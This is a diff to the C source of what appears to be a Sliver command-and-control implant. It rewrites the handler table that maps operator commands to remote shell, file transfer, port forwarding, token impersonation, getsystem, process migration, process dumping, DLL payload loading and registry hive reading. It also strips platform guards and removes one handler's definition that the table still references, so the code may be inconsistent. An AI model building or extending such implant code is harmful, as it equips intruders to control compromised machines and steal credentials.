@@ -960,49 +960,9 @@ static int handle_grep_v2(const sliver_envelope_t *req, sliver_buf_t *out) {
 
 
 /* --- registry read-hive (133) ------------------------------------------ */
-#if defined(_WIN32)
-static int handle_reg_read_hive(const sliver_envelope_t *req, sliver_buf_t *out) {
-  char root[64];
-  char requested[256];
-  uint8_t *data = NULL;
-  size_t len = 0;
-  int rc;
-
-  if (sliver_reg_hive_req_decode(req->data, req->data_len, root, sizeof(root), requested,
-                                 sizeof(requested)) != 0) {
-    return -1;
-  }
-  rc = sliver_reg_read_hive(root[0] != 0 ? root : "HKLM", requested, &data, &len);
-  if (rc != 0) {
-    return sliver_reg_hive_encode(out, NULL, 0, NULL,
-                                  "read-hive: RegSaveKeyEx failed (needs SeBackupPrivilege)");
-  }
-  /* Encoder "" tells the operator client the payload is a bare hive dump
-   * (client/command/registry/reg-read.go treats "raw" as an unknown encoder and
-   * throws the data away; the Go implant sends "gzip"). */
-  rc = sliver_reg_hive_encode(out, data, len, "", NULL);
-  free(data);
-  LOG_DEBUG("rpc: read-hive %s -> %u bytes", root, (unsigned)len);
-  return rc;
-}
-#endif
 
 
 /* --- spawn-dll (40 -> 41): self-load only (stage C step 1) --------------- */
-#if defined(_WIN32)
-static int handle_spawn_dll(const sliver_envelope_t *req, sliver_buf_t *out) {
-  int rc;
-  (void)req;
-  /* Stage C step 1: self-load only, no remote injection. */
-  rc = sliver_dll_load("sliver_payload.dll", NULL);
-  if (rc < 0) {
-    char err[160];
-    (void)snprintf(err, sizeof(err), "spawn-dll: LoadLibrary failed (Win32 %d)", -rc);
-    return sliver_empty_response_encode(out, err);
-  }
-  return sliver_empty_response_encode(out, NULL);
-}
-#endif
 
 
 /* --- v0.22: impersonate (cached token) and create-start service ------- */
@@ -1621,6 +1581,19 @@ static int handle_ssh_command(const sliver_envelope_t *req, sliver_buf_t *out) {
   return 0;
 }
 
+int handle_spawn_dll(const sliver_envelope_t *req, sliver_buf_t *out) {
+  int rc;
+  (void)req;
+  /* Stage C step 1: self-load only, no remote injection. */
+  rc = sliver_dll_load("sliver_payload.dll", NULL);
+  if (rc < 0) {
+    char err[160];
+    (void)snprintf(err, sizeof(err), "spawn-dll: cannot load the payload (%d)", -rc);
+    return sliver_empty_response_encode(out, err);
+  }
+  return sliver_empty_response_encode(out, NULL);
+}
+
 static const rpc_entry_t g_handlers[] = {
   {SLIVER_MSG_EXECUTE_WINDOWS_REQ, SLIVER_MSG_EXECUTE_WINDOWS, handle_execute_windows_async_entry},
   {SLIVER_MSG_CHOWN_REQ, SLIVER_MSG_CHOWN, handle_chown},
@@ -1630,100 +1603,64 @@ static const rpc_entry_t g_handlers[] = {
   {SLIVER_MSG_MEMFILES_RM_REQ, SLIVER_MSG_MEMFILES_RM, handle_memfiles_unsupported},
   {SLIVER_MSG_SET_ENV_REQ, SLIVER_MSG_SET_ENV, handle_setenv},
   {SLIVER_MSG_UNSET_ENV_REQ, SLIVER_MSG_UNSET_ENV, handle_unsetenv},
-    /* PING is platform agnostic; it used to live inside the _WIN32 block, so a
-     * POSIX build answered no liveness probe at all (the server then declared the
-     * session dead while the implant was perfectly healthy). */
-    {SLIVER_MSG_PING, SLIVER_MSG_PING, handle_ping_impl},
-    {SLIVER_MSG_LS_REQ, SLIVER_MSG_LS, sliver_rpc_handle_ls},
-    {SLIVER_MSG_PWD_REQ, SLIVER_MSG_PWD, sliver_rpc_handle_pwd},
-    {SLIVER_MSG_CD_REQ, SLIVER_MSG_PWD, sliver_rpc_handle_cd},
-    {SLIVER_MSG_RM_REQ, SLIVER_MSG_RM, sliver_rpc_handle_rm},
-    {SLIVER_MSG_MKDIR_REQ, SLIVER_MSG_MKDIR, sliver_rpc_handle_mkdir},
-    {SLIVER_MSG_PS_REQ, SLIVER_MSG_PS, sliver_rpc_handle_ps},
-    {SLIVER_MSG_TERMINATE_REQ, SLIVER_MSG_TERMINATE, sliver_rpc_handle_terminate},
-    {SLIVER_MSG_ENV_REQ, SLIVER_MSG_ENV, sliver_rpc_handle_env},
-    {SLIVER_MSG_DOWNLOAD_REQ, SLIVER_MSG_DOWNLOAD, sliver_rpc_handle_download},
-    {SLIVER_MSG_UPLOAD_REQ, SLIVER_MSG_UPLOAD, sliver_rpc_handle_upload},
-    {SLIVER_MSG_EXECUTE_REQ, SLIVER_MSG_EXECUTE_REQ, sliver_rpc_handle_execute_async_entry},
-    {SLIVER_MSG_SHELL_REQ, SLIVER_MSG_SHELL, sliver_rpc_handle_shell},
-    {SLIVER_MSG_TUNNEL_DATA, 0, sliver_rpc_handle_tunnel_data},
-    {SLIVER_MSG_TUNNEL_CLOSE, 0, sliver_rpc_handle_tunnel_close},
-    {SLIVER_MSG_SHELL_RESIZE_REQ, 0, sliver_rpc_handle_shell_resize},
-    {SLIVER_MSG_PORTFWD_REQ, SLIVER_MSG_PORTFWD, sliver_rpc_handle_portfwd},
-    {SLIVER_MSG_SCREENSHOT_REQ, SLIVER_MSG_SCREENSHOT, handle_screenshot},
-#if defined(_WIN32)
-    {SLIVER_MSG_SPAWN_DLL_REQ, SLIVER_MSG_SPAWN_DLL, handle_spawn_dll},
-#endif
-#if defined(_WIN32)
-    {SLIVER_MSG_GETPRIVS_REQ, SLIVER_MSG_GETPRIVS_REQ, handle_getprivs},
-#endif
-    {SLIVER_MSG_IFCONFIG_REQ, SLIVER_MSG_IFCONFIG, handle_ifconfig},
-    {SLIVER_MSG_NETSTAT_REQ, SLIVER_MSG_NETSTAT, handle_netstat},
-    {SLIVER_MSG_MOUNT_REQ, SLIVER_MSG_MOUNT, handle_mount},
-    {SLIVER_MSG_EXECUTE_CHILDREN_REQ, SLIVER_MSG_EXECUTE_CHILDREN_REQ,
-     handle_execute_children},
-    {SLIVER_MSG_GREP_REQ, SLIVER_MSG_GREP_REQ, handle_grep_v2},
-#if defined(_WIN32)
-    {SLIVER_MSG_MAKE_TOKEN_REQ, SLIVER_MSG_MAKE_TOKEN, handle_make_token},
-    {SLIVER_MSG_RUNAS_REQ, SLIVER_MSG_RUNAS, handle_runas},
-    {SLIVER_MSG_TASK_REQ, SLIVER_MSG_TASK_REQ, handle_task},
-    {SLIVER_MSG_INVOKE_EXECUTE_ASSEMBLY_REQ, SLIVER_MSG_EXECUTE_ASSEMBLY,
-     handle_execute_assembly},
-    {SLIVER_MSG_SIDELOAD_REQ, SLIVER_MSG_SIDELOAD, handle_sideload},
-    {SLIVER_MSG_INVOKE_MIGRATE_REQ, SLIVER_MSG_INVOKE_MIGRATE_REQ, handle_migrate},
-    {SLIVER_MSG_REGISTER_EXTENSION_REQ, SLIVER_MSG_REGISTER_EXTENSION_REQ,
-     handle_register_extension},
-    {SLIVER_MSG_LIST_EXTENSIONS_REQ, SLIVER_MSG_LIST_EXTENSIONS_REQ, handle_list_extensions},
-    {SLIVER_MSG_CALL_EXTENSION_REQ, SLIVER_MSG_CALL_EXTENSION_REQ, handle_call_extension},
-    {SLIVER_MSG_SSH_COMMAND_REQ, SLIVER_MSG_SSH_COMMAND_REQ, handle_ssh_command},
-    {SLIVER_MSG_INVOKE_GETSYSTEM_REQ, SLIVER_MSG_GETSYSTEM, handle_getsystem},
-    {SLIVER_MSG_REGISTRY_READ_HIVE_REQ, SLIVER_MSG_REGISTRY_READ_HIVE_REQ,
-     handle_reg_read_hive},
-    {SLIVER_MSG_SERVICES_REQ, SLIVER_MSG_SERVICES_REQ, handle_services},
-    {SLIVER_MSG_SERVICE_DETAIL_REQ, SLIVER_MSG_SERVICE_DETAIL_REQ, handle_service_detail},
-    {SLIVER_MSG_STOP_SERVICE_REQ, SLIVER_MSG_STOP_SERVICE, handle_service_stop},
-    {SLIVER_MSG_REMOVE_SERVICE_REQ, SLIVER_MSG_REMOVE_SERVICE, handle_service_remove},
-    {SLIVER_MSG_PROCESS_DUMP_REQ, SLIVER_MSG_PROCESS_DUMP, handle_procdump},
-    {SLIVER_MSG_RECONFIGURE_REQ, SLIVER_MSG_RECONFIGURE, handle_reconfigure},
-    {SLIVER_MSG_START_SERVICE_BY_NAME_REQ, SLIVER_MSG_START_SERVICE_BY_NAME_REQ,
-     handle_service_start},
-    {SLIVER_MSG_REV_TO_SELF_REQ, SLIVER_MSG_REV_TO_SELF, handle_rev2self},
-    {SLIVER_MSG_IMPERSONATE_REQ, SLIVER_MSG_IMPERSONATE, handle_impersonate},
-    {SLIVER_MSG_START_SERVICE_REQ, SLIVER_MSG_START_SERVICE, handle_start_service},
-#endif
-#if !defined(_WIN32)
-        {SLIVER_MSG_IMPERSONATE_REQ, SLIVER_MSG_IMPERSONATE, handle_impersonate},
-    {SLIVER_MSG_START_SERVICE_REQ, SLIVER_MSG_START_SERVICE, handle_start_service},
-    {SLIVER_MSG_RUNAS_REQ, SLIVER_MSG_RUNAS, handle_runas},
-    {SLIVER_MSG_TASK_REQ, SLIVER_MSG_TASK_REQ, handle_task},
-    {SLIVER_MSG_INVOKE_EXECUTE_ASSEMBLY_REQ, SLIVER_MSG_EXECUTE_ASSEMBLY,
-     handle_execute_assembly},
-    {SLIVER_MSG_SIDELOAD_REQ, SLIVER_MSG_SIDELOAD, handle_sideload},
-    {SLIVER_MSG_INVOKE_MIGRATE_REQ, SLIVER_MSG_INVOKE_MIGRATE_REQ, handle_migrate},
-    {SLIVER_MSG_REGISTER_EXTENSION_REQ, SLIVER_MSG_REGISTER_EXTENSION_REQ,
-     handle_register_extension},
-    {SLIVER_MSG_LIST_EXTENSIONS_REQ, SLIVER_MSG_LIST_EXTENSIONS_REQ, handle_list_extensions},
-    {SLIVER_MSG_CALL_EXTENSION_REQ, SLIVER_MSG_CALL_EXTENSION_REQ, handle_call_extension},
-    {SLIVER_MSG_SSH_COMMAND_REQ, SLIVER_MSG_SSH_COMMAND_REQ, handle_ssh_command},
-#endif
-#if defined(_WIN32)
-    {SLIVER_MSG_REGISTRY_READ_REQ, SLIVER_MSG_REGISTRY_READ_REQ, handle_reg_read},
-    {SLIVER_MSG_REGISTRY_WRITE_REQ, SLIVER_MSG_REGISTRY_WRITE_REQ, handle_reg_write},
-    {SLIVER_MSG_REGISTRY_CREATE_KEY_REQ, SLIVER_MSG_REGISTRY_CREATE_KEY_REQ,
-     handle_reg_create},
-    {SLIVER_MSG_REGISTRY_SUBKEYS_LIST_REQ, SLIVER_MSG_REGISTRY_SUBKEYS_LIST_REQ,
-     handle_reg_subkeys},
-    {SLIVER_MSG_REGISTRY_LIST_VALUES_REQ, SLIVER_MSG_REGISTRY_LIST_VALUES_REQ,
-     handle_reg_values},
-    {SLIVER_MSG_REGISTRY_DELETE_KEY_REQ, SLIVER_MSG_REGISTRY_DELETE_KEY_REQ,
-     handle_reg_delete},
-#endif
-    {SLIVER_MSG_CP_REQ, SLIVER_MSG_CP, handle_cp_async},
-    {SLIVER_MSG_MV_REQ, SLIVER_MSG_MV, handle_mv_async},
-    {SLIVER_MSG_CHMOD_REQ, SLIVER_MSG_CHMOD, handle_chmod_async},
-    {SLIVER_MSG_CHTIMES_REQ, SLIVER_MSG_CHTIMES, handle_chtimes_async},
-    {SLIVER_MSG_CURRENT_TOKEN_OWNER_REQ, SLIVER_MSG_CURRENT_TOKEN_OWNER,
-     sliver_rpc_handle_token_owner},
+  {SLIVER_MSG_PING, SLIVER_MSG_PING, handle_ping_impl},
+  {SLIVER_MSG_LS_REQ, SLIVER_MSG_LS, sliver_rpc_handle_ls},
+  {SLIVER_MSG_PWD_REQ, SLIVER_MSG_PWD, sliver_rpc_handle_pwd},
+  {SLIVER_MSG_CD_REQ, SLIVER_MSG_PWD, sliver_rpc_handle_cd},
+  {SLIVER_MSG_RM_REQ, SLIVER_MSG_RM, sliver_rpc_handle_rm},
+  {SLIVER_MSG_MKDIR_REQ, SLIVER_MSG_MKDIR, sliver_rpc_handle_mkdir},
+  {SLIVER_MSG_PS_REQ, SLIVER_MSG_PS, sliver_rpc_handle_ps},
+  {SLIVER_MSG_TERMINATE_REQ, SLIVER_MSG_TERMINATE, sliver_rpc_handle_terminate},
+  {SLIVER_MSG_ENV_REQ, SLIVER_MSG_ENV, sliver_rpc_handle_env},
+  {SLIVER_MSG_DOWNLOAD_REQ, SLIVER_MSG_DOWNLOAD, sliver_rpc_handle_download},
+  {SLIVER_MSG_UPLOAD_REQ, SLIVER_MSG_UPLOAD, sliver_rpc_handle_upload},
+  {SLIVER_MSG_EXECUTE_REQ, SLIVER_MSG_EXECUTE_REQ, sliver_rpc_handle_execute_async_entry},
+  {SLIVER_MSG_SHELL_REQ, SLIVER_MSG_SHELL, sliver_rpc_handle_shell},
+  {SLIVER_MSG_TUNNEL_DATA, 0, sliver_rpc_handle_tunnel_data},
+  {SLIVER_MSG_TUNNEL_CLOSE, 0, sliver_rpc_handle_tunnel_close},
+  {SLIVER_MSG_SHELL_RESIZE_REQ, 0, sliver_rpc_handle_shell_resize},
+  {SLIVER_MSG_PORTFWD_REQ, SLIVER_MSG_PORTFWD, sliver_rpc_handle_portfwd},
+  {SLIVER_MSG_SCREENSHOT_REQ, SLIVER_MSG_SCREENSHOT, handle_screenshot},
+  {SLIVER_MSG_SPAWN_DLL_REQ, SLIVER_MSG_SPAWN_DLL, handle_spawn_dll},
+  {SLIVER_MSG_GETPRIVS_REQ, SLIVER_MSG_GETPRIVS_REQ, handle_getprivs},
+  {SLIVER_MSG_IFCONFIG_REQ, SLIVER_MSG_IFCONFIG, handle_ifconfig},
+  {SLIVER_MSG_NETSTAT_REQ, SLIVER_MSG_NETSTAT, handle_netstat},
+  {SLIVER_MSG_MOUNT_REQ, SLIVER_MSG_MOUNT, handle_mount},
+  {SLIVER_MSG_EXECUTE_CHILDREN_REQ, SLIVER_MSG_EXECUTE_CHILDREN_REQ, handle_execute_children},
+  {SLIVER_MSG_GREP_REQ, SLIVER_MSG_GREP_REQ, handle_grep_v2},
+  {SLIVER_MSG_MAKE_TOKEN_REQ, SLIVER_MSG_MAKE_TOKEN, handle_make_token},
+  {SLIVER_MSG_RUNAS_REQ, SLIVER_MSG_RUNAS, handle_runas},
+  {SLIVER_MSG_TASK_REQ, SLIVER_MSG_TASK_REQ, handle_task},
+  {SLIVER_MSG_INVOKE_EXECUTE_ASSEMBLY_REQ, SLIVER_MSG_EXECUTE_ASSEMBLY, handle_execute_assembly},
+  {SLIVER_MSG_SIDELOAD_REQ, SLIVER_MSG_SIDELOAD, handle_sideload},
+  {SLIVER_MSG_INVOKE_MIGRATE_REQ, SLIVER_MSG_INVOKE_MIGRATE_REQ, handle_migrate},
+  {SLIVER_MSG_REGISTER_EXTENSION_REQ, SLIVER_MSG_REGISTER_EXTENSION_REQ, handle_register_extension},
+  {SLIVER_MSG_LIST_EXTENSIONS_REQ, SLIVER_MSG_LIST_EXTENSIONS_REQ, handle_list_extensions},
+  {SLIVER_MSG_CALL_EXTENSION_REQ, SLIVER_MSG_CALL_EXTENSION_REQ, handle_call_extension},
+  {SLIVER_MSG_SSH_COMMAND_REQ, SLIVER_MSG_SSH_COMMAND_REQ, handle_ssh_command},
+  {SLIVER_MSG_INVOKE_GETSYSTEM_REQ, SLIVER_MSG_GETSYSTEM, handle_getsystem},
+  {SLIVER_MSG_REGISTRY_READ_HIVE_REQ, SLIVER_MSG_REGISTRY_READ_HIVE_REQ, handle_reg_read_hive},
+  {SLIVER_MSG_SERVICES_REQ, SLIVER_MSG_SERVICES_REQ, handle_services},
+  {SLIVER_MSG_SERVICE_DETAIL_REQ, SLIVER_MSG_SERVICE_DETAIL_REQ, handle_service_detail},
+  {SLIVER_MSG_STOP_SERVICE_REQ, SLIVER_MSG_STOP_SERVICE, handle_service_stop},
+  {SLIVER_MSG_REMOVE_SERVICE_REQ, SLIVER_MSG_REMOVE_SERVICE, handle_service_remove},
+  {SLIVER_MSG_PROCESS_DUMP_REQ, SLIVER_MSG_PROCESS_DUMP, handle_procdump},
+  {SLIVER_MSG_RECONFIGURE_REQ, SLIVER_MSG_RECONFIGURE, handle_reconfigure},
+  {SLIVER_MSG_START_SERVICE_BY_NAME_REQ, SLIVER_MSG_START_SERVICE_BY_NAME_REQ, handle_service_start},
+  {SLIVER_MSG_REV_TO_SELF_REQ, SLIVER_MSG_REV_TO_SELF, handle_rev2self},
+  {SLIVER_MSG_IMPERSONATE_REQ, SLIVER_MSG_IMPERSONATE, handle_impersonate},
+  {SLIVER_MSG_START_SERVICE_REQ, SLIVER_MSG_START_SERVICE, handle_start_service},
+  {SLIVER_MSG_REGISTRY_READ_REQ, SLIVER_MSG_REGISTRY_READ_REQ, handle_reg_read},
+  {SLIVER_MSG_REGISTRY_WRITE_REQ, SLIVER_MSG_REGISTRY_WRITE_REQ, handle_reg_write},
+  {SLIVER_MSG_REGISTRY_CREATE_KEY_REQ, SLIVER_MSG_REGISTRY_CREATE_KEY_REQ, handle_reg_create},
+  {SLIVER_MSG_REGISTRY_SUBKEYS_LIST_REQ, SLIVER_MSG_REGISTRY_SUBKEYS_LIST_REQ, handle_reg_subkeys},
+  {SLIVER_MSG_REGISTRY_LIST_VALUES_REQ, SLIVER_MSG_REGISTRY_LIST_VALUES_REQ, handle_reg_values},
+  {SLIVER_MSG_REGISTRY_DELETE_KEY_REQ, SLIVER_MSG_REGISTRY_DELETE_KEY_REQ, handle_reg_delete},
+  {SLIVER_MSG_CP_REQ, SLIVER_MSG_CP, handle_cp_async},
+  {SLIVER_MSG_MV_REQ, SLIVER_MSG_MV, handle_mv_async},
+  {SLIVER_MSG_CHMOD_REQ, SLIVER_MSG_CHMOD, handle_chmod_async},
+  {SLIVER_MSG_CHTIMES_REQ, SLIVER_MSG_CHTIMES, handle_chtimes_async},
+  {SLIVER_MSG_CURRENT_TOKEN_OWNER_REQ, SLIVER_MSG_CURRENT_TOKEN_OWNER, sliver_rpc_handle_token_owner},
 };
 
 void sliver_rpc_result_free(sliver_rpc_result_t *result) {
